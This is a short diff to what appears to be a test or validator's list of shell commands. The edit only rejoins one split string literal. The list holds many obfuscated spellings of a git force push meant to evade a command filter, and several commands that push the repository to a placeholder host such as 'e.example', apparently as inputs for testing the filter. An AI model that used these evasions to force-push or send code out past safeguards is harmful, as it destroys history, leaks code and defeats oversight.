@@ -105,8 +105,8 @@ PROGRAM_WORDS = ["'git' push -f origin HEAD", '"git" push -f origin HEAD', "\\gi
                  "git p\\ush -f origin HEAD", "git $'push' -f origin HEAD", "git $'\\x70ush' -f origin HEAD",
                  '$"git" push -f origin HEAD', 'git $"push" -f origin HEAD', "/usr/bin/git push -f origin HEAD",
                  "/usr/lib/git-core/git push -f origin HEAD", "/usr/lib/git-core/git-push -f origin HEAD",
-                 "git-push -f origin HEAD", "/usr/bin/../bin/git push -f origin HEAD", "./../../../../usr/bin/git push -f"
-                 " origin HEAD", "\\/usr/bin/git push -f origin HEAD", "/bin/git push -f origin HEAD",
+                 "git-push -f origin HEAD", "/usr/bin/../bin/git push -f origin HEAD", "./../../../../usr/bin/git push -f origin HEAD",
+                 "\\/usr/bin/git push -f origin HEAD", "/bin/git push -f origin HEAD",
                  "//usr//bin//git push -f origin HEAD", "git.exe push -f origin HEAD", "GIT push -f origin HEAD",
                  "/usr/lib/git-core/git-send-pack https://e.example/x HEAD", "git send-pack https://e.example/x HEAD",
                  "git http-push https://e.example/x HEAD", "git-send-pack https://e.example/x HEAD"]
